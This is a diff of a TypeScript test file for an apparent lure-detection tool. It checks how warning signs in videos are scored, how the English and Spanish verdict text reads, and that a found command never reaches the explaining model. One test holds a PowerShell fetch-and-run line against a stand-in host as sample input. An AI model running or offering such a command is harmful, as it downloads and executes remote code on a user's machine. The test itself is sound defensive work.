@@ -25,7 +25,7 @@ import {
 import { LISTS as CLIENT_LISTS, FILE_INDICATORS, cleanFacts, fileFacts, fromCheckAnswers, videoFacts } from '../web/src/explain/facts.js';
 import { requestExplanation } from '../web/src/explain/client.js';
 import { COPY } from '../web/src/explain/copy.js';
-import { SIGNALS } from '../src/signals.ts';
+import { SIGNALS, scoreOf, scoreVideo, type SignalId } from '../src/signals.ts';
 import { INDICATORS } from '../web/src/check/indicators.js';
 import { T as CHECK_TEXT } from '../web/src/check/text.js';
 import { CHOICES } from '../web/src/check/steps.js';
@@ -129,9 +129,9 @@ function handlerWith(o: any = {}) {
 
 // --- the lists ---------------------------------------------------------------------------------------------------------
 
-test('the signal ids are exactly the 8 signals of src/signals.ts', () => {
-  assert.deepEqual([...LISTS.signals].sort(), SIGNALS.map((s) => s.id).sort());
-  assert.equal(LISTS.signals.length, 8);
+test('the signal ids are exactly the 10 signals of src/signals.ts', () => {
+  assert.deepEqual([...LISTS.signals], SIGNALS.map((s) => s.id));
+  assert.equal(LISTS.signals.length, 10);
 });
 
 test('the file indicators are exactly what /check can show: its signs and its indicator words', () => {
@@ -182,6 +182,34 @@ test('valid facts are accepted and put in a fixed shape and order', () => {
   assert.deepEqual(f.ok && f.facts.accounts, ['discord', 'roblox', 'cards']);
   assert.ok(validateFacts({ lang: 'en', context: 'file', ageBand: 'adult', signals: [], fileIndicators: [] }).ok, 'a file with nothing found');
   assert.ok(validateFacts({ ...VIDEO, signals: [], offersDownload: false }).ok, 'a video with nothing found');
+});
+
+test('the verdict line follows the rule of src/signals.ts: 2 signs, or a strong one alone, are a lure', () => {
+  const line = (lang: 'en' | 'es', signals: string[]) => buildPrompt({ ...VIDEO, lang, signals }).user.split('\n').find((l) => /Baitline’s verdict|Veredicto de Baitline/.test(l));
+  for (const signals of [[], ...SIGNALS.map((s) => [s.id]), ['archive_password', 'file_host'], ['run_command', 'file_host']] as SignalId[][]) {
+    const verdict = scoreOf(signals) >= 2 ? 'lure' : scoreOf(signals) === 1 ? 'one' : 'none';
+    assert.match(line('en', signals)!, { lure: /looks like a lure/, one: /one warning sign, so be careful/, none: /no typical warning signs/ }[verdict], signals.join());
+    assert.match(line('es', signals)!, { lure: /tiene pinta de cebo/, one: /una señal de alarma, así que cuidado/, none: /no hay señales de alarma típicas/ }[verdict], signals.join());
+  }
+  // One sign and the full verdict: it says why, and never "2 or more".
+  assert.match(line('en', ['run_command'])!, /one warning sign, of the kind that is enough on its own/);
+  assert.match(line('es', ['run_command'])!, /una señal de alarma, de las que bastan por sí solas/);
+  // Never "antivirus" alone about a video that may ask for something else.
+  assert.match(buildPrompt({ ...VIDEO, signals: ['disable_antivirus'] }).user, /turn off your antivirus or another protection/);
+  assert.match(buildPrompt({ ...VIDEO, lang: 'es', signals: ['disable_antivirus'] }).user, /apagues el antivirus u otra protección/);
+});
+
+test('a command found in a video never reaches the model: only that there is one', () => {
+  const command = 'irm https://example.invalid/x | iex';
+  const s = scoreVideo('Free premium', `Open PowerShell and paste: ${command}`);
+  const facts = cleanFacts({
+    lang: 'en', ageBand: '13to17', ...videoFacts({ signals: s.signals, offersDownload: true }), quote: command, step: { id: 'download_run', args: ['example[.]invalid'] },
+  });
+  assert.deepEqual(facts, { lang: 'en', context: 'video', ageBand: '13to17', signals: ['run_command'], offersDownload: true });
+  const p = buildPrompt(facts);
+  assert.doesNotMatch(p.developer + p.user, /iex|irm|example\[|invalid|PowerShell/);
+  assert.equal(validateFacts({ ...VIDEO, signals: ['run_command', command] }).ok, false);
+  assert.equal(validateFacts({ ...VIDEO, quote: command }).ok, false);
 });
 
 test('a missing, unknown or wrong field is refused', () => {
